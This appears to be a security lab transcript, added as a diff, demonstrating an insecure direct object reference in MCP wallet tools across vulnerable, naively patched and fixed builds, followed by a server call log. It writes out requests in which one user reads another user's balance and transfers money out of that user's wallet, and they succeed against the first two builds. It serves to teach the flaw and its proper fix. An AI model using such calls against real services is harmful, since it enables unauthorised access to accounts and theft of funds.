@@ -1,0 +1,124 @@
+== who is the session, and what does the app think ==
+$ POST /login  (bob@globex.test)
+
+== tools/list, vulnerable build ==
+$ POST /mcp {"method":"tools/list"} -H 'x-lab-build: vuln'
+{"jsonrpc":"2.0","id":1,"result":{"tools":[{"name":"wallet_balance","description":"Return a wallet balance. Pass the user id you are working for.","inputSchema":{"type":"object","properties":{"user_id":{"type":"integer","description":"the user to look up"}},"required":["user_id"]}},{"name":"wallet_transfer","description":"Move money between two wallets.","inputSchema":{"type":"object","properties":{"from_user_id":{"type":"integer"},"to_user_id":{"type":"integer"},"amount":{"type":"integer"}},"required":["from_user_id","to_user_id","amount"]}}]}}
+
+== control: bob asks for bob ==
+$ POST /mcp tools/call wallet_balance {user_id: 2}   (bob's cookie)
+{"jsonrpc":"2.0","id":2,"result":{"content":[{"type":"text","text":"{\"user_id\":2,\"currency\":\"EGP\",\"balance\":1200}"}]}}
+
+== attack: bob asks for alice, same cookie ==
+$ POST /mcp tools/call wallet_balance {user_id: 1}   (bob's cookie)
+{"jsonrpc":"2.0","id":3,"result":{"content":[{"type":"text","text":"{\"user_id\":1,\"currency\":\"EGP\",\"balance\":4800}"}]}}
+
+== the same attack, and money moves ==
+$ POST /mcp tools/call wallet_transfer {from_user_id: 1, to_user_id: 2, amount: 50000}
+{"jsonrpc":"2.0","id":4,"result":{"content":[{"type":"text","text":"{\"from_user_id\":1,\"to_user_id\":2,\"amount\":500}"}]}}
+$ POST /mcp tools/call wallet_balance {user_id: 1}   (alice, after)
+{"jsonrpc":"2.0","id":5,"result":{"content":[{"type":"text","text":"{\"user_id\":1,\"currency\":\"EGP\",\"balance\":4300}"}]}}
+$ POST /mcp tools/call wallet_balance {user_id: 2}   (bob, after)
+{"jsonrpc":"2.0","id":6,"result":{"content":[{"type":"text","text":"{\"user_id\":2,\"currency\":\"EGP\",\"balance\":1700}"}]}}
+
+== the fix that fails: the parameter is gone from the schema ==
+$ POST /mcp {"method":"tools/list"} -H 'x-lab-build: naive'
+{"jsonrpc":"2.0","id":7,"result":{"tools":[{"name":"wallet_balance","description":"Return the balance of the signed-in user.","inputSchema":{"type":"object","properties":{}}},{"name":"wallet_transfer","description":"Move money from the signed-in user to another wallet.","inputSchema":{"type":"object","properties":{"to_user_id":{"type":"integer"},"amount":{"type":"integer"}},"required":["to_user_id","amount"]}}]}}
+$ the same attack against that build
+{"jsonrpc":"2.0","id":8,"result":{"content":[{"type":"text","text":"{\"user_id\":1,\"currency\":\"EGP\",\"balance\":4300}"}]}}
+$ and the other tool, which the patch never touched
+{"jsonrpc":"2.0","id":81,"result":{"content":[{"type":"text","text":"{\"from_user_id\":1,\"to_user_id\":2,\"amount\":250}"}]}}
+
+== the fix that holds ==
+$ POST /mcp tools/call wallet_balance {user_id: 1} -H 'x-lab-build: fixed'
+{"jsonrpc":"2.0","id":9,"error":{"code":-32602,"message":"unexpected argument: user_id"}}
+$ the same request plus one harmless argument
+{"jsonrpc":"2.0","id":10,"error":{"code":-32602,"message":"unexpected argument: user_id"}}
+$ the same transfer, against the build that holds
+{"jsonrpc":"2.0","id":82,"error":{"code":-32602,"message":"unexpected argument: from_user_id"}}
+$ the call the tool is actually for
+{"jsonrpc":"2.0","id":11,"result":{"content":[{"type":"text","text":"{\"user_id\":2,\"currency\":\"EGP\",\"balance\":1950}"}]}}
+
+== what the server recorded ==
+{
+  "count": 11,
+  "rows": [
+    {
+      "session_user": 2,
+      "tool": "wallet_balance",
+      "args": "{\"user_id\":2}",
+      "read_user": 2,
+      "at": "2026-12-13T01:21:36.703Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_balance",
+      "args": "{\"user_id\":1}",
+      "read_user": 1,
+      "at": "2026-12-13T01:21:36.728Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_transfer",
+      "args": "{\"from_user_id\":1,\"to_user_id\":2,\"amount\":50000}",
+      "read_user": 1,
+      "at": "2026-12-13T01:21:36.754Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_balance",
+      "args": "{\"user_id\":1}",
+      "read_user": 1,
+      "at": "2026-12-13T01:21:36.778Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_balance",
+      "args": "{\"user_id\":2}",
+      "read_user": 2,
+      "at": "2026-12-13T01:21:36.806Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_balance",
+      "args": "{\"user_id\":1}",
+      "read_user": 1,
+      "at": "2026-12-13T01:21:36.851Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_transfer",
+      "args": "{\"from_user_id\":1,\"to_user_id\":2,\"amount\":25000}",
+      "read_user": 1,
+      "at": "2026-12-13T01:21:36.875Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_balance",
+      "args": "{\"user_id\":1}",
+      "read_user": null,
+      "at": "2026-12-13T01:21:36.899Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_balance",
+      "args": "{\"user_id\":1,\"currency\":\"EGP\"}",
+      "read_user": null,
+      "at": "2026-12-13T01:21:36.923Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_transfer",
+      "args": "{\"from_user_id\":1,\"to_user_id\":2,\"amount\":25000}",
+      "read_user": null,
+      "at": "2026-12-13T01:21:36.946Z"
+    },
+    {
+      "session_user": 2,
+      "tool": "wallet_balance",
+      "args": "{\"currency\":\"EGP\"}",
+      "read_user": 2,
+      "at": "2026-12-13T01:21:36.970Z"
+    }
+  ]
+}
